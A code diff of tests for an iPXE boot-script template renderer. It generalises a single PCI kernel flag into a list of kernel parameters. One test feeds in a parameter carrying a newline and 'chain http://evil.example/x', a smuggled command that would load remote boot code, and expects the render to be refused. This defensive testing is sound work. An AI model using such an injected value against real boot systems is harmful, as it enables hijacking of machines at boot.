@@ -26,17 +26,26 @@ function args(overrides: Partial<RenderDiscoveryArgs> = {}): RenderDiscoveryArgs
     serial_port: null,
     job_id: 'j',
     kernel_network: [],
-    pci_realloc_off: false,
+    kernel_params: [],
     flavor: 'full',
     ...overrides,
   };
 }
 
-describe('brokkr_live.ipxe.njk (real template) pci=noats', () => {
-  // the option must reach the kernel line itself, a stalled live boot never gets far enough to report it missing
-  it('adds pci=noats to the kernel line only when asked', async () => {
-    expect(await realRenderer().render_discovery(args({ pci_noats: true }))).toContain('  pci=noats \\\n  nohibernate');
-    expect(await realRenderer().render_discovery(args())).not.toContain('noats');
+describe('brokkr_live.ipxe.njk (real template) kernel_params', () => {
+  // the words must reach the kernel line itself, a stalled live boot never gets far enough to report one missing
+  it('adds each kernel param to the kernel line, and nothing without one', async () => {
+    expect(
+      await realRenderer().render_discovery(args({ kernel_params: ['pci=realloc=off', 'pci=noats'] })),
+    ).toContain('  pci=realloc=off \\\n  pci=noats \\\n  nohibernate');
+    expect(await realRenderer().render_discovery(args())).not.toContain('pci=');
+  });
+
+  // the words come from an operator-edited column: one that could add script lines must stop the render
+  it('refuses a kernel param that would rewrite the boot script', async () => {
+    await expect(
+      realRenderer().render_discovery(args({ kernel_params: ['pci=noats\nchain http://evil.example/x'] })),
+    ).rejects.toThrow(/kernel parameter/);
   });
 });
 
